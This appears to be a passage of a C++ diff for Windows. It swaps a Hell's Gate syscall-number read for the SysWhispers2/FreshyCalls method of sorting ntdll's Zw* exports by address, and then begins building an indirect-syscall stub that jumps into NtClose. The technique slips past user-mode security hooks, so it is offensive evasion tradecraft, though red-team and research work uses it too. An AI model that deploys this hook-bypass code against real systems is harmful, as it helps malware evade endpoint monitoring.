@@ -52,8 +52,30 @@ int main()
     {
         BYTE* yield = (BYTE*)GetProcAddress(ntdll, "NtYieldExecution");
         BYTE* close = (BYTE*)GetProcAddress(ntdll, "NtClose");
-        // the SSN is read from the unhooked NtYieldExecution stub (Hell's Gate style)
-        DWORD ssn = (yield[0] == 0x4C && yield[3] == 0xB8) ? *(DWORD*)(yield + 4) : 0xFFFF;
+        // The SSN is derived the way SysWhispers2 / FreshyCalls do it, which works even when every
+        // stub is hooked: the service number is the index of the Zw* export when sorted by address.
+        DWORD ssn = 0xFFFF;
+        {
+            auto* base = (BYTE*)ntdll;
+            auto* nt = (IMAGE_NT_HEADERS64*)(base + ((IMAGE_DOS_HEADER*)base)->e_lfanew);
+            auto* exp = (IMAGE_EXPORT_DIRECTORY*)(base + nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress);
+            auto* names = (DWORD*)(base + exp->AddressOfNames);
+            auto* ords = (WORD*)(base + exp->AddressOfNameOrdinals);
+            auto* funcs = (DWORD*)(base + exp->AddressOfFunctions);
+            DWORD target = 0;
+            for (DWORD i = 0; i < exp->NumberOfNames; ++i)
+                if (strcmp((const char*)(base + names[i]), "ZwYieldExecution") == 0)
+                    target = funcs[ords[i]];
+            DWORD below = 0;
+            for (DWORD i = 0; target && i < exp->NumberOfNames; ++i) {
+                const char* n = (const char*)(base + names[i]);
+                if (n[0] == 'Z' && n[1] == 'w' && funcs[ords[i]] < target)
+                    ++below;
+            }
+            if (target)
+                ssn = below;
+        }
+        (void)yield;
         BYTE* page = (BYTE*)VirtualAlloc(nullptr, 4096, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
         if (page && ssn != 0xFFFF) {
             // mov r10, rcx ; mov eax, ssn ; mov r11, close+0x12 ; jmp r11
